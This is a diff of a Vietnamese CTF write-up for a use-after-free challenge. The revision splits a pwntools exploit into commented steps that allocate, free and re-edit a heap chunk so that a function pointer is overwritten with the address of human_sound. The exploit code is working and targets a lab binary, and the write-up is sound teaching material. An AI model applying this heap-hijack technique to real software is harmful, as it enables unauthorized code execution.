@@ -68,7 +68,6 @@ Vì No PIE nên các địa chỉ binary tĩnh.
 
 ## Khai thác
 
-
 <img width="753" height="230" alt="image" src="https://github.com/user-attachments/assets/2315e147-9945-4fce-85e5-0d067116f1ec" />
 
 Khi gọi `add_pet(v5)` thì sẽ tạo được 1 chunk kích thước 0x20. Khi free chunk này thì nó sẽ được đưa vào bins để tái sử dụng.
@@ -77,20 +76,28 @@ Nếu ta dùng `edit_pet(v5)` và yêu cầu kích thước 0x10 thì sẽ lấy
 
 Lúc này ta có thể ghi đè lên `pet_list[a1]->sound`.
 
-    #!/usr/bin/env python3
-    from pwn import *
-    context.binary=exe=ELF('./uaf',checksec=False)
-    p=process(exe.path)
-    
+
+- Đầu tiên gọi `add_pet(0)`, name size phải nhập kích thước sao cho khác 0x20 để khi free lưu vào bins khác.
+
+<br>
+
     p.sendlineafter(b'>',b'1')
     p.sendlineafter(b'Index:',b'0')
     p.sendlineafter(b'>',b'2')
     p.sendlineafter(b'Name size:',b'32')
     p.sendlineafter(b'Name:',b'first')
-    
+
+- free chunk pet_list[0] để đưa vào bins
+  
+<br>
+
     p.sendlineafter(b'>',b'3')
     p.sendlineafter(b'Index:',b'0')
-    
+
+- Gọi `edit_pet(0)` để ghi đè `human_sound()` lên chunk vừa free
+  
+<br>
+
     p.sendlineafter(b'>',b'2')
     p.sendlineafter(b'Index:',b'0')
     p.sendlineafter(b'Name size:',b'16')
@@ -98,7 +105,11 @@ Lúc này ta có thể ghi đè lên `pet_list[a1]->sound`.
     payload=b'A'*8
     payload+=p64(exe.sym['human_sound'])[:7]    //nhập 15 BYTES do fgets chèn NULL BYTE ở cuối
     p.sendlineafter(b'Name:',payload)
-    
+
+- Gọi `play_sound(0)` gọi hàm `human_sound()`
+  
+<br>
+
     p.sendlineafter(b'>',b'4')
     p.sendlineafter(b'Index:',b'0')
     
